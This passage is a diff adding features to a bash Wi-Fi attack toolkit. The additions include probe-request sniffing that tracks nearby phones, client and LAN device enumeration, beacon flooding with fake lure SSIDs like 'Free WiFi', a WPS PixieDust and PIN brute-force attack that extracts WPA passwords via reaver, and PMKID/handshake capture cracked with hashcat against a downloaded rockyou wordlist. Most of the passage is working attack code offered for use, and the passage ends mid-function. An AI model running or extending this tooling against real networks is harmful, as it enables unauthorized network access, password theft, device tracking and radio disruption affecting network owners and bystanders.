+  local ch; ch=$(iw dev "$IFACE" info | awk '/channel/{print $2" "$3" "$4}' | tr -d ',')
+  printf '  channel %s\n' "${ch:-—}"
+  printf '  txpower %s\n' "$(iw dev "$IFACE" info | awk '/txpower/{print $2" "$3}')"
+  printf '  phy     %s\n' "$phy"
+  printf '  NM      %s\n' "$(nm_managed_state 2>/dev/null || echo n/a)"
+  local rk; rk=$(rfkill list wifi 2>/dev/null | awk '/Soft/{print $3; exit}')
+  printf '  rfkill  soft=%s\n' "${rk:-n/a}"
+  printf '  mon-vif %s\n' "$([[ -d /sys/class/net/${IFACE%mon}mon ]] && echo "${IFACE%mon}mon present" || echo "creates ${IFACE%mon}mon (working path)")"
+  printf '  tools   %s\n' "$(have aireplay-ng && echo aireplay-ng; have mdk4 && echo mdk4)"
+}
+
+# ================= v2 additions =================
+
+V2_DIR=$(cd "$(dirname "$(readlink -f -- "${BASH_SOURCE[0]:-$0}")")" && pwd)
+CAP_DIR=$V2_DIR/captures
+WORD_DIR=$V2_DIR/wordlists
+POT=$CAP_DIR/hashcat.pot
+TWIN_ACTIVE=0
+TWIN_PIDS=()
+TWIN_NAT=""
+
+ts() { date +%Y%m%d-%H%M%S; }
+
+ensure_out() {
+  mkdir -p "$CAP_DIR/sessions" 2>/dev/null || die "cannot create $CAP_DIR"
+  if [[ -n ${SUDO_UID:-} && ${SUDO_UID:-0} -ne 0 ]]; then
+    chown "$SUDO_UID:${SUDO_GID:-$SUDO_UID}" "$CAP_DIR" "$CAP_DIR/sessions" 2>/dev/null || true
+  fi
+}
+
+fperm() {  # give captured files back to the invoking user
+  if [[ -n ${SUDO_UID:-} && ${SUDO_UID:-0} -ne 0 && -e ${1:-} ]]; then
+    chown "$SUDO_UID:${SUDO_GID:-$SUDO_UID}" "$1" 2>/dev/null || true
+  fi
+  return 0
+}
+
+ask() {  # $1 prompt -> 0 yes (default) / 1 no
+  local a
+  read -r -p "$1 [Y/n] " a || return 1
+  [[ $a == n* || $a == N* ]] && return 1
+  return 0
+}
+
+ensure_monitor() {
+  if ! is_monitor; then do_monitor; fi
+  ip link set "$IFACE" up 2>/dev/null
+  is_monitor || die "could not enter monitor mode on $IFACE"
+}
+
+prep_scan() {  # snapshot + put the card in a mode where iw scan works
+  snapshot
+  local t; t=$(cur_type)
+  if [[ $t == monitor ]]; then ensure_managed; wait_up; return 0; fi
+  if [[ $t != managed ]]; then
+    nm_present && { nmcli device set "$IFACE" managed no >/dev/null 2>&1; nmcli device disconnect "$IFACE" >/dev/null 2>&1; }
+    ip link set "$IFACE" down 2>/dev/null
+    iw dev "$IFACE" set type managed 2>/dev/null || true
+    ip link set "$IFACE" up 2>/dev/null
+    sleep 0.4
+  else
+    ip link set "$IFACE" up 2>/dev/null
+    [[ $(nm_is_managed) != yes ]] && nm_set_managed yes
+    sleep 0.3
+  fi
+  rfkill unblock wifi 2>/dev/null
+  wait_up
+}
+
+freq_to_chanspec() {  # 2437 -> 6a (2.4), 5200 -> 40b (5), 5955+ -> c (6)
+  local f=${1%%.*} ch
+  ch=$(chan_of "$f")
+  [[ -n $ch && $ch != 0 ]] || return 1
+  if (( f < 2500 )); then printf '%sa\n' "$ch"
+  elif (( f < 5950 )); then printf '%sb\n' "$ch"
+  else printf '%sc\n' "$ch"; fi
+}
+
+select_lines() {  # $1 = data (newline records), $2 = all|1,3-5
+  local data=$1 sel=${2:-all}
+  if [[ -z $sel || $sel == all || $sel == a ]]; then printf '%s\n' "$data"; return 0; fi
+  printf '%s\n' "$data" | awk -v want="$sel" '
+    BEGIN{ gsub(/[[:space:]]/,"",want); n=split(want,parts,",");
+      for(i=1;i<=n;i++){ if(parts[i]~/-/){split(parts[i],r,"-"); for(x=r[1];x<=r[2];x++) w[x]=1} else w[parts[i]]=1 } }
+    { if (++c in w) print }'
+}
+
+# ---------- radar: passive probe-request sniffer ----------
+
+do_radar() {
+  local chans="1,6,11" hop=0.5 dur=0 csv="" req="" notify=0 knownfile=""
+  while (( $# )); do
+    case $1 in
+      -c|--channels) chans=$2; shift 2 ;;
+      --hop) hop=$2; shift 2 ;;
+      -t|--time) dur=$2; shift 2 ;;
+      --csv) csv=$2; shift 2 ;;
+      --notify) notify=1; shift ;;
+      --known) knownfile=$2; shift 2 ;;
+      -i|--iface) req=$2; shift 2 ;;
+      -h|--help) echo "radar [-i iface] [-c 1,6,11] [--hop SEC] [-t SEC] [--csv FILE] [--notify] [--known FILE]"; return 0 ;;
+      *) die "radar: unknown argument '$1'" ;;
+    esac
+  done
+  need_root; resolve_iface "${req:-}"
+  have python3 || die "python3 is required for radar"
+  python3 -c 'import scapy' >/dev/null 2>&1 || die "python3-scapy is required for radar (pacman -S python-scapy)"
+  [[ -f $V2_DIR/lib/radar.py ]] || die "missing $V2_DIR/lib/radar.py"
+  ensure_out
+  local hf=""
+  if ! is_monitor; then
+    prep_scan
+    hf=$(tmpfile)
+    iw dev "$IFACE" scan 2>/dev/null | awk '
+      /^BSS /{ b=$2; sub(/\(.*/,"",b) }
+      /^[ \t]*SSID:/{ x=$0; sub(/^[ \t]*SSID:[ \t]*/,"",x); if(x=="") print b }' >"$hf" 2>/dev/null || true
+  fi
+  [[ -n $csv ]] || csv="$CAP_DIR/radar-$(ts).csv"
+  [[ -n $knownfile ]] || knownfile="$CAP_DIR/radar-known.json"
+  say "radar on $IFACE — channels $chans, hop ${hop}s — passive, nothing is sent"
+  note "probe requests leak the SSIDs phones remember (and hidden AP names from probe responses)"
+  if (( notify )); then
+    note "notifications: yangi / tanish qurilma paydo bo'lganda desktop bildirishnoma + ovoz"
+  fi
+  note "known list: $knownfile (tanish qurilmalar '*' bilan belgilanadi)"
+  ensure_monitor
+  local nargs=()
+  (( notify )) && nargs+=(--notify)
+  python3 "$V2_DIR/lib/radar.py" --iface "$IFACE" --channels "$chans" --hop "$hop" \
+    --time "$dur" --csv "$csv" --hidden "${hf:-}" --known "$knownfile" "${nargs[@]}"
+  fperm "$csv"; fperm "$knownfile"
+  [[ -n $hf ]] && rm -f "$hf"
+  ok "saved $csv"
+}
+
+
+# ---------- clients: who is connected to which AP + LAN device names ----------
+
+do_clients() {
+  local req="" secs=15 spec="" pat="" lan=0
+  while (( $# )); do
+    case $1 in
+      -i|--iface) req=$2; shift 2 ;;
+      -t|--time) secs=$2; shift 2 ;;
+      -c|--channels) spec=$2; shift 2 ;;
+      --lan) lan=1; shift ;;
+      -h|--help) echo "clients [pattern] [-t SECS] [-c CH[,CH]] [--lan] [-i iface]"; return 0 ;;
+      -*) die "clients: unknown argument '$1'" ;;
+      *) pat=$1; shift ;;
+    esac
+  done
+  need_root; ensure_out
+  local py=python3; [[ -x /usr/bin/python3 ]] && py=/usr/bin/python3
+  "$py" -c 'import scapy' >/dev/null 2>&1 || die "python3-scapy is required"
+
+  if (( lan )); then
+    [[ -f $V2_DIR/lib/lan_scan.py ]] || die "missing $V2_DIR/lib/lan_scan.py"
+    if [[ -n $req ]]; then
+      [[ -d /sys/class/net/$req ]] || die "no such interface: $req"
+      IFACE=$req
+    else
+      IFACE=$(ip -4 route get 1.1.1.1 2>/dev/null | awk '{for(i=1;i<=NF;i++) if($i=="dev"){print $(i+1); exit}}')
+      [[ -n $IFACE && -d /sys/class/net/$IFACE ]] || IFACE=$(detect_iface)
+    fi
+    local ip; ip=$(ip -4 -o addr show dev "$IFACE" 2>/dev/null | awk '{print $4}' | head -1)
+    [[ -n $ip ]] || die "$IFACE has no IPv4 address — connect it to the Wi-Fi / LAN first (or stop the hotspot)"
+    have nmap || warn "nmap not installed — only ARP + mDNS + SSDP will be used"
+    local csv="$CAP_DIR/lan-$(ts).csv"
+    say "LAN scan on $IFACE ($ip) — nmap + mDNS/avahi + SSDP + ARP"
+    note "device names (iPhone, Galaxy, TV model, PC hostname…) come from what the devices themselves announce"
+    "$py" "$V2_DIR/lib/lan_scan.py" --iface "$IFACE" --csv "$csv" || true
+    fperm "$csv"; ok "saved $csv"
+    return
+  fi
+
+  resolve_iface "${req:-}"
+  have tcpdump || die "tcpdump is required"
+  [[ -f $V2_DIR/lib/clients_parse.py ]] || die "missing $V2_DIR/lib/clients_parse.py"
+  prep_scan
+  local raw; raw=$(tmpfile)
+  iw dev "$IFACE" scan >"$raw" 2>/dev/null || warn "iw scan failed"
+  local matches; matches=$(parse_iw "$raw" "$pat")
+  if [[ -n $pat && -z $matches ]]; then rm -f "$raw"; die "no AP matches '$pat'"; fi
+  if [[ -z $matches ]]; then rm -f "$raw"; die "no APs found to watch"; fi
+
+  local -a chans=()
+  if [[ -n $spec ]]; then
+    IFS=' ' read -r -a chans <<< "$(printf '%s' "$spec" | tr ',' ' ')"
+  else
+    local chlist
+    chlist=$(printf '%s\n' "$matches" | cut -f2 | sort -un | while read -r f; do [[ -n $f ]] && chan_of "${f%%.*}"; done | awk '!seen[$0]++ && $0 != 0')
+    read -r -a chans <<< "$chlist"
+  fi
+  [[ ${#chans[@]} -gt 0 ]] || { rm -f "$raw"; die "no channels to watch"; }
+  printf '\n%s--- target APs ---%s\n' "$c_b" "$c_0"
+  printf '%s\n' "$matches" | awk -F'\t' '{ band=($2<2500?"2.4":($2<5950?"5":"6")); printf "  %-18s %-4s ch %-3s %s\n", $4, band, $3, substr($5,1,30) }'
+  rm -f "$raw"
+
+  local per=$secs
+  if (( ${#chans[@]} > 1 )); then per=$(( secs / ${#chans[@]} )); (( per < 5 )) && per=5; fi
+  say "watching $IFACE ~${secs}s — channels: $(printf '%s ' "${chans[@]}")(${per}s each)"
+  note "passive: every data frame is mapped to AP→client; vendor comes from the MAC (phones often use a random MAC)"
+  snapshot; ensure_monitor
+  local -a pcaps=()
+  local i=0 ch pc
+  for ch in "${chans[@]}"; do
+    i=$((i+1)); pc="$CAP_DIR/clients-$(ts)-$i-ch$ch.pcap"
+    tune "$ch" quiet || { warn "cannot tune to ch $ch — skip"; continue; }
+    ip link set "$IFACE" up 2>/dev/null
+    timeout --signal=INT --kill-after=3 "$per" tcpdump -i "$IFACE" -w "$pc" -s 512 "type mgt or type data" >/dev/null 2>&1 || true
+    fperm "$pc"
+    [[ -s $pc ]] && pcaps+=("$pc")
+  done
+  (( ${#pcaps[@]} > 0 )) || die "nothing captured"
+  local csv="$CAP_DIR/clients-$(ts).csv"
+  "$py" "$V2_DIR/lib/clients_parse.py" --csv "$csv" "${pcaps[@]}"
+  fperm "$csv"
+  ok "saved $csv"
+  note "real names (iPhone, Galaxy, TV model…): run '$PROG clients --lan' while connected to your own network/hotspot"
+}
+
+# ---------- beacon: fixed-BSSID beacon spam + SSID marquee ----------
+
+ensure_beacon_bin() {
+  if [[ -x $V2_DIR/lib/beacon_inject ]]; then return 0; fi
+  have gcc || die "gcc is required to build lib/beacon_inject (or run ./install.sh)"
+  say "building lib/beacon_inject"
+  gcc -O2 -o "$V2_DIR/lib/beacon_inject" "$V2_DIR/lib/beacon_inject.c" -lpcap \
+    || die "could not build lib/beacon_inject (needs libpcap headers: pacman -S libpcap)"
+}
+
+do_beacon() {
+  local -a texts=()
+  local file="" art="" ch=6 pps=100 step=700 dur=0 limit=0 bssid="" req=""
+  while (( $# )); do
+    case $1 in
+      -t|--text) texts+=("$2"); shift 2 ;;
+      -f|--file) file=$2; shift 2 ;;
+      -T|--art) art=$2; shift 2 ;;
+      -c|--channel) ch=$2; shift 2 ;;
+      -s|--pps) pps=$2; shift 2 ;;
+      --step) step=$2; shift 2 ;;
+      --time) dur=$2; shift 2 ;;
+      -n|--passes) limit=$2; shift 2 ;;
+      -b|--bssid) bssid=$2; shift 2 ;;
+      -i|--iface) req=$2; shift 2 ;;
+      -h|--help) echo "beacon [-t SSID]... [-f FILE] [-T 'marquee text'] [-c CH] [-s PPS] [--step MS] [--time SEC] [-n PASSES] [--bssid MAC]"; return 0 ;;
+      *) die "beacon: unknown argument '$1'" ;;
+    esac
+  done
+  need_root; resolve_iface "${req:-}"
+  ensure_beacon_bin
+  ensure_out
+  [[ -n $bssid ]] || bssid=$(printf '02:%02x:%02x:%02x:%02x:%02x' $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%256)))
+
+  local mode="" arg=""
+  if [[ -n $art ]]; then
+    mode=marquee; arg=$art
+    if [[ ${#art} -le 16 ]]; then note "text is ≤16 bytes — it will show as one static SSID on BSSID $bssid"; fi
+    say "SSID marquee on $IFACE ch $ch, BSSID $bssid, ${pps} pps, step ${step}ms"
+    note "the same BSSID changes its SSID → nearby Wi-Fi lists should scroll: '$art'"
+  else
+    local list; list=$(tmpfile)
+    : > "$list"
+    if [[ -n $file ]]; then
+      [[ -r $file ]] || die "cannot read $file"
+      cat "$file" >> "$list"
+    fi
+    local t
+    for t in "${texts[@]}"; do printf '%s\n' "$t" >> "$list"; done
+    if [[ ! -s $list ]]; then
+      cat >> "$list" <<'EOF'
+KIRISH BEPUL
+Free WiFi
+Starbucks
+McDonald's Free WiFi
+iPhone
+AndroidAP
+Get 1000MB FREE
+Guest
+TP-LINK_5G
+Rickroll
+EOF
+    fi
+    mode=list; arg=$list
+    local n; n=$(grep -c . "$list")
+    say "beacon flood on $IFACE ch $ch — $n SSID(s) at ${pps} pps"
+    note "each SSID gets its own BSSID (base $bssid) — phones nearby list fake APs"
+  fi
+
+  snapshot
+  ensure_monitor
+  tune "$ch" || die "cannot tune $IFACE to ch $ch"
+  printf '%sCtrl-C to stop (card auto-restores)%s\n\n' "$c_y" "$c_0"
+  local rc=0
+  if [[ $mode == marquee ]]; then
+    local -a bargs=("$V2_DIR/lib/beacon_inject" "$IFACE" "$ch" "$pps" "$bssid" marquee "$art" "$step" "$dur" "$limit")
+    "${bargs[@]}" 2>/dev/null || rc=$?
+  else
+    local -a bargs=("$V2_DIR/lib/beacon_inject" "$IFACE" "$ch" "$pps" "$bssid" list "$arg" 0 "$dur" 0)
+    "${bargs[@]}" 2>/dev/null || rc=$?
+  fi
+  [[ $mode == list && -f $arg ]] && rm -f "$arg"
+  (( rc == 0 )) || warn "beacon_inject exited with $rc"
+  ok "stopped"
+}
+
+# ---------- wps: WPS discovery + PixieDust via reaver ----------
+
+wps_scan() {  # $1 = optional ssid pattern; fills WPS_APS and prints a table
+  local pat=${1:-} raw
+  raw=$(tmpfile)
+  prep_scan
+  if ! iw dev "$IFACE" scan >"$raw" 2>/dev/null; then
+    rm -f "$raw"; warn "iw scan failed"; return 1
+  fi
+  WPS_APS=$(awk -v pat="$pat" '
+    function chan(f){ if(f>=2407&&f<=2472) return int((f-2407)/5); if(f>=2484&&f<=2485) return 14; if(f>=5180&&f<=5885) return int((f-5000)/5+0.5); return 0 }
+    function flush(){ if(b!="" && wps && freq>0 && freq<5950 && ch>0 && (pat=="" || tolower(ss) ~ tolower(pat)))
+        printf "%s\t%d\t%.1f\t%s\t%s\t%s\n", b, ch, sig, (ss==""?"<hidden>":ss), (man==""?"?":man), (mod==""?"?":mod) }
+    /^BSS /{ flush(); b=$2; sub(/\(.*/,"",b); ss=""; freq=0; sig=-100; wps=0; man=""; mod=""; ch=0; next }
+    /^[ \t]*freq:/{ freq=$2+0; ch=chan(freq) }
+    /^[ \t]*signal:/{ sig=$2+0 }
+    /^[ \t]*SSID:/{ x=$0; sub(/^[ \t]*SSID:[ \t]*/,"",x); ss=x }
+    /^[ \t]*WPS:/{ wps=1; next }
+    wps && /Manufacturer:/{ x=$0; sub(/^.*Manufacturer:[ \t]*/,"",x); man=x }
+    wps && /Model:/{ x=$0; sub(/^.*Model:[ \t]*/,"",x); mod=x }
+    END{ flush() }' "$raw" | sort -t$'\t' -k3,3nr)
+  rm -f "$raw"
+  [[ -n $WPS_APS ]] || return 1
+  printf '\n%s #  SIGNAL  CH  BSSID              SSID                 VENDOR / MODEL%s\n' "$c_d" "$c_0"
+  printf '%s\n' "$WPS_APS" | awk -F'\t' '{ printf "%-3d %6.1f  %-3d %-18s %-20s %s %s\n", NR, $3, $2, $1, substr($4,1,20), $5, $6 }'
+  printf '\n%s%d WPS-enabled AP(s)%s\n' "$c_d" "$(printf '%s\n' "$WPS_APS" | wc -l)" "$c_0"
+}
+
+wps_probe() {  # $1 bssid $2 ch $3 secs $4 logfile
+  timeout --signal=INT --kill-after=5 "$3" reaver -i "$IFACE" -b "$1" -c "$2" -K 1 -N -vv >"$4" 2>&1 || true
+  fperm "$4"
+}
+
+wps_fetch_psk() {  # $1 bssid $2 ch $3 pin $4 logfile -> prints psk
+  timeout --kill-after=5 30 reaver -i "$IFACE" -b "$1" -c "$2" -p "$3" -N -vv >"$4" 2>&1 || true
+  fperm "$4"
+  sed -n "s/.*WPA PSK: *'\([^']*\)'.*/\1/p" "$4" | tail -1
+}
+
+do_wps() {
+  local req="" secs=25 brute=0 sel="" pat="" retries=2
+  while (( $# )); do
+    case $1 in
+      -i|--iface) req=$2; shift 2 ;;
+      -t|--timeout) secs=$2; shift 2 ;;
+      -r|--retries) retries=$2; shift 2 ;;
+      -k|--brute) brute=1; shift ;;
+      -a|--all) sel=all; shift ;;
+      -h|--help) echo "wps [pattern] [-a] [-k] [-t SECS] [-r TRIES] [-i iface]"; return 0 ;;
+      -*) die "wps: unknown flag $1" ;;
+      *) pat=$1; shift ;;
+    esac
+  done
+  [[ $retries =~ ^[0-9]+$ ]] && (( retries >= 1 )) || retries=1
+  need_root; resolve_iface "${req:-}"; ensure_out
+  have reaver || die "reaver is required (pacman -S reaver pixiewps)"
+  wps_scan "$pat" || die "no WPS-enabled AP found${pat:+ matching '$pat'}"
+  if [[ -z $sel ]]; then
+    printf '\n%sselect%s [all, 1, 3-5] > ' "$c_d" "$c_0"
+    read -r sel || die "aborted"
+  fi
+  local targets; targets=$(select_lines "$WPS_APS" "$sel")
+  [[ -n $targets ]] || die "nothing selected"
+
+  say "PixieDust on $IFACE — each AP gets up to ${secs}s (press Ctrl-C to stop, card auto-restores)"
+  note "PixieDust only works on some chipsets (Ralink/MediaTek/Realtek and a few Broadcom); patched APs fall back to a slow PIN brute force"
+
+  local found=0
+  while IFS=$'\t' read -r bssid ch sig ssid man mod; do
+    [[ -n $bssid ]] || continue
+    printf '\n%s--- %s  %s  ch %s  [%s %s] ---%s\n' "$c_b" "$ssid" "$bssid" "$ch" "$man" "$mod" "$c_0"
+    if ! is_monitor; then do_monitor; fi
+    ip link set "$IFACE" up 2>/dev/null
+    if ! tune "$ch" quiet; then warn "cannot tune $IFACE to ch $ch — skipping"; continue; fi
+    local safe=${ssid//[^A-Za-z0-9._-]/_}
+    local pin="" psk="" log="" attempt=0 m1=0 m3=0 pixfail=0 deauth=0 reason=""
+    while (( attempt < retries )); do
+      attempt=$((attempt+1))
+      log="$CAP_DIR/sessions/wps-${safe}-$(ts)-try${attempt}.log"
+      if (( attempt > 1 )); then
+        note "retry $attempt/$retries — re-tuning ch $ch"
+        sleep 1
+        tune "$ch" quiet || true
+      fi
+      say "probe: $bssid ch $ch — attempt $attempt/$retries (pixie, up to ${secs}s)"
+      wps_probe "$bssid" "$ch" "$secs" "$log"
+
+      pin=$(sed -n "s/.*WPS PIN: *'\([^']*\)'.*/\1/p" "$log" | tail -1)
+      psk=$(sed -n "s/.*WPA PSK: *'\([^']*\)'.*/\1/p" "$log" | tail -1)
+      if [[ -n $pin && -z $psk ]]; then
+        say "PIN found ($pin) — asking the AP for the PSK with it"
+        psk=$(wps_fetch_psk "$bssid" "$ch" "$pin" "${log%.log}-psk.log")
+      fi
+      [[ -n $pin || -n $psk ]] && break
+
+      m1=$(grep -c 'Received M1 message' "$log" 2>/dev/null || true)
+      m3=$(grep -cE 'Received M[35] message' "$log" 2>/dev/null || true)
+      deauth=$(grep -c 'Received deauth request' "$log" 2>/dev/null || true)
+      pixfail=0; grep -q 'Pixiewps fail' "$log" 2>/dev/null && pixfail=1
+      if (( pixfail )); then
+        reason="PixieDust ran to the end but pixiewps failed — AP uses a non-weak key (firmware patched)"
+        break                         # a retry will not change this
+      elif (( m1 > 0 && m3 > 0 )); then
+        reason="WPS exchange completed (M1+M3) but no PIN recovered — AP likely patched"
+        break
+      elif (( m1 > 0 )); then
+        reason="AP sent M1 but never answered our M2/M3 — monitor-mode data TX or AP quirk"
+      elif (( deauth > 0 )); then
+        reason="AP deauthenticated us right after association"
+      else
+        reason="no WPS response (weak signal, WPS off, or AP ignores our frames)"
+      fi
+      (( attempt < retries )) && note "flaky exchange — will retry (attempt $((attempt+1))/$retries)"
+    done
+    if [[ -n $pin || -n $psk ]]; then
+      found=1
+      local res="$CAP_DIR/sessions/WPS-RESULT-$(ts).txt"
+      { echo "# $(date)  ssid=$ssid  bssid=$bssid  ch=$ch  vendor=$man $mod"
+        echo "PIN: ${pin:-?}"; echo "PSK: ${psk:-?}"; } > "$res"; fperm "$res"
+      printf '\n%s  *** WPS OPEN ***%s  %s\n  PIN: %s\n  WPA PSK: %s\n  saved: %s\n' \
+        "$c_g" "$c_0" "$ssid" "${pin:-?}" "${psk:-?}" "$res"
+      continue
+    fi
+    warn "$reason"
+    note "log: $log"
+
+    local do_brute=$brute
+    if (( !do_brute )) && [[ -t 0 ]] && ask "try incremental PIN brute force on $ssid? (slow, can lock WPS)"; then do_brute=1; fi
+    if (( do_brute )); then
+      say "incremental PIN attack on $bssid — Ctrl-C stops (card auto-restores)"
+      local blo="${log%.log}-brute.log"
+      if [[ -t 1 ]]; then
+        reaver -i "$IFACE" -b "$bssid" -c "$ch" -d 3 -l 60 -L -N -vv 2>&1 | tee "$blo" || true
+      else
+        reaver -i "$IFACE" -b "$bssid" -c "$ch" -d 3 -l 60 -L -N -vv >"$blo" 2>&1 || true
+      fi
+      fperm "$blo"
+      pin=$(sed -n "s/.*WPS PIN: *'\([^']*\)'.*/\1/p" "$blo" | tail -1)
+      psk=$(sed -n "s/.*WPA PSK: *'\([^']*\)'.*/\1/p" "$blo" | tail -1)
+      if [[ -n $pin || -n $psk ]]; then
+        found=1
+        local res="$CAP_DIR/sessions/WPS-RESULT-$(ts).txt"
+        { echo "# $(date)  ssid=$ssid  bssid=$bssid  ch=$ch"; echo "PIN: ${pin:-?}"; echo "PSK: ${psk:-?}"; } > "$res"
+        fperm "$res"
+        printf '\n%s  *** WPS OPEN ***%s  %s\n  PIN: %s\n  WPA PSK: %s\n  saved: %s\n' \
+          "$c_g" "$c_0" "$ssid" "${pin:-?}" "${psk:-?}" "$res"
+      fi
+    fi
+    note "kept $log"
+  done <<< "$targets"
+  (( found )) || warn "no WPS PIN recovered"
+}
+
+# ---------- crack: PMKID / handshake capture + hashcat ----------
+
+resolve_wordlist() {
+  local wl=${1:-}
+  [[ -n $wl ]] || wl=$WORD_DIR/rockyou.txt
+  if [[ ! -f $wl && -z ${1:-} && -f /usr/share/wordlists/rockyou.txt ]]; then
+    wl=/usr/share/wordlists/rockyou.txt
+  fi
+  if [[ ! -f $wl ]]; then
+    if [[ -z ${1:-} && $wl == "$WORD_DIR/rockyou.txt" ]] && ask "wordlist not found — download rockyou.txt (51 MB gz → 134 MB) into wordlists/?"; then
+      mkdir -p "$WORD_DIR"
+      curl -fL --retry 3 -# -o "$wl.gz" \
+        "https://raw.githubusercontent.com/praetorian-inc/Hob0Rules/master/wordlists/rockyou.txt.gz" >&2 || die "download failed"
+      gzip -dkf "$wl.gz" && rm -f "$wl.gz"
+      fperm "$wl"
+    else
+      die "wordlist not found: $wl"
+    fi
+  fi
+  printf '%s' "$wl"
+}
+
+hex2str() {
+  local py=python3; [[ -x /usr/bin/python3 ]] && py=/usr/bin/python3
+  "$py" -c 'import sys
+try:
+    sys.stdout.write(bytes.fromhex(sys.argv[1]).decode("utf-8", "replace"))
+except Exception:
+    sys.stdout.write("?")' "$1"
+}
+
+show_cracked() {  # $1 hash file
+  local hash=$1 out essidhex essid plain line n=0 outf
+  have hashcat || die "hashcat is required (pacman -S hashcat)"
+  out=$(hashcat -m 22000 "$hash" --potfile-path "$POT" --show --quiet 2>/dev/null)
+  if [[ -z $out ]]; then
+    warn "no password found yet (not in the wordlist / potfile)"
+    return 1
+  fi
+  printf '\n%s=== CRACKED ===%s\n' "$c_b" "$c_0"
+  while IFS= read -r line; do
+    [[ -z $line ]] && continue
+    essidhex=$(awk -F'*' '{print $6}' <<< "$line")
+    essid=$(hex2str "$essidhex")
+    plain=${line##*:}
+    printf '  %s%-24s%s  password: %s%s%s\n' "$c_b" "${essid:-?}" "$c_0" "$c_g" "$plain" "$c_0"
+    n=$((n+1))
+  done <<< "$out"
+  outf="$CAP_DIR/sessions/cracked-$(ts).txt"
+  { echo "# cracked $(date)"; echo "$out"; } > "$outf"; fperm "$outf"
+  ok "$n hash(es) cracked — saved $outf"
+}
+
+run_crack() {  # $1 hash file, $2 optional wordlist
+  local hash=$1 wl arg
+  have hashcat || die "hashcat is required (pacman -S hashcat)"
+  wl=$(resolve_wordlist "${2:-}") || exit 1
+  mkdir -p "$CAP_DIR"
+  say "hashcat -m 22000 — wordlist: $wl"
+  note "offline check: each candidate is verified against the captured EAPOL/PMKID; Ctrl-C stops, potfile is kept"
+  hashcat -m 22000 "$hash" "$wl" --potfile-path "$POT" --status --status-timer=10 -w 3 2>&1 \
+    | grep -v 'Rusticl warning' | sed 's/^/    /'
+  fperm "$POT"
+  show_cracked "$hash"
+}
+
+do_crack() {
+  local req="" spec="" pat="" secs=180 wl="" pcap="" hash="" show_only=0 nocrack=0
+  while (( $# )); do
+    case $1 in
+      -i|--iface) req=$2; shift 2 ;;
+      -c|--channels) spec=$2; shift 2 ;;
+      -p|--pattern) pat=$2; shift 2 ;;
+      -T|--time) secs=$2; shift 2 ;;
+      -w|--wordlist) wl=$2; shift 2 ;;
+      -f|--file) pcap=$2; shift 2 ;;
+      -H|--hash) hash=$2; shift 2 ;;
+      --show) show_only=1; shift ;;
+      --no-crack) nocrack=1; shift ;;
+      -h|--help) echo "crack [pattern] [-c '6a,40b'] [-T SECS] [-w WORDLIST] [-f PCAPNG] [-H HASHFILE] [--show] [--no-crack] [-i iface]"; return 0 ;;
+      -*) die "crack: unknown flag $1" ;;
+      *) pat=$1; shift ;;
+    esac
+  done
+  need_root; resolve_iface "${req:-}"; ensure_out
+
+  if (( show_only )); then
+    [[ -n $hash ]] || die "--show needs -H HASHFILE"
+    [[ -s $hash ]] || die "no such hash file: $hash"
+    show_cracked "$hash"; return
+  fi
+
+  if [[ -n $pcap ]]; then
+    [[ -r $pcap ]] || die "cannot read $pcap"
+  elif [[ -n $hash ]]; then
+    [[ -s $hash ]] || die "no such hash file: $hash"
+  else
+    # ----- capture -----
+    have hcxdumptool || die "hcxdumptool is required (pacman -S hcxdumptool hcxtools)"
+    have hcxpcapngtool || die "hcxtools is required (pacman -S hcxtools)"
+    prep_scan
+    local raw; raw=$(tmpfile)
+    iw dev "$IFACE" scan >"$raw" 2>/dev/null || warn "iw scan failed"
+    local matches; matches=$(parse_iw "$raw" "$pat")
+    if [[ -n $pat && -z $matches ]]; then rm -f "$raw"; die "no AP matches '$pat'"; fi
+    if [[ -z $spec ]]; then
+      spec=$(printf '%s\n' "$matches" | cut -f2 | sort -un | while read -r f; do [[ -n $f ]] && freq_to_chanspec "$f"; done | paste -sd,)
+      [[ -n $spec ]] || spec="1a,6a,11a"
+    fi
+    rm -f "$raw"
+    if [[ -n $matches ]]; then
+      printf '\n%s--- target APs ---%s\n' "$c_b" "$c_0"
+      printf '%s\n' "$matches" | awk -F'\t' '{
+        band=($2<2500?"2.4":($2<5950?"5":"6"));
+        printf "  %-18s %-4s ch %-3s %s\n", $4, band, $3, substr($5,1,28) }'
+    fi
+    say "capturing PMKID / EAPOL — channels $spec, ~${secs}s total (Ctrl-C stops early, card auto-restores)"
+    note "PMKID needs no client. Plain handshakes need a client connecting/roaming on the target — keep a phone active on it."
+    snapshot
+    ensure_monitor
+    local -a chans=()
+    IFS=' ' read -r -a chans <<< "$(printf '%s' "$spec" | tr ',' ' ')"
+    local per=$secs
+    if (( ${#chans[@]} > 1 )); then
+      per=$(( secs / ${#chans[@]} )); (( per < 8 )) && per=8
+    fi
+    local -a pcaps=()
+    local i=0 chs pc
+    for chs in "${chans[@]}"; do
+      i=$((i+1))
+      pc="$CAP_DIR/pmkid-$(date +%Y%m%d-%H%M%S)-$i-${chs}.pcapng"
+      say "  channel $chs: ${per}s → $(basename "$pc")"
+      ip link set "$IFACE" up 2>/dev/null
+      if [[ -t 1 ]]; then
+        timeout --signal=INT "$per" hcxdumptool -i "$IFACE" -c "$chs" -t 2 -w "$pc" --rds=4 >/dev/null 2>&1 || true
+      else
+        timeout --signal=INT "$per" hcxdumptool -i "$IFACE" -c "$chs" -t 2 -w "$pc" >/dev/null 2>&1 || true
+      fi
+      fperm "$pc"
+      if [[ -s $pc ]]; then pcaps+=("$pc"); else warn "no capture for channel $chs (hcxdumptool could not arm it?)"; fi
+    done
+    (( ${#pcaps[@]} > 0 )) || die "hcxdumptool wrote no capture files"
+    hash="$CAP_DIR/pmkid-$(date +%Y%m%d-%H%M%S).22000"
+    hcxpcapngtool -o "$hash" "${pcaps[@]}" >/dev/null 2>&1 || true
+    fperm "$hash"
+    if [[ ! -s $hash ]]; then
+      warn "no PMKID/EAPOL hash found in ${#pcaps[@]} capture(s)"
+      note "captures kept: ${pcaps[*]}"
+      note "PMKID only comes from APs that support it (often 802.11r/roaming ones). Try longer, add a client that reconnects, or another AP."
+      return 1
+    fi
+    ok "$(wc -l < "$hash" | tr -d ' ') hash(es) written → $hash"
+    (( nocrack )) && { note "crack later: $PROG crack -H '$hash' -w <wordlist>"; return 0; }
+  fi
+
+  if [[ -n $pcap ]]; then
+    have hcxpcapngtool || die "hcxtools is required (pacman -S hcxtools)"
+    hash="$CAP_DIR/pmkid-$(date +%Y%m%d-%H%M%S).22000"
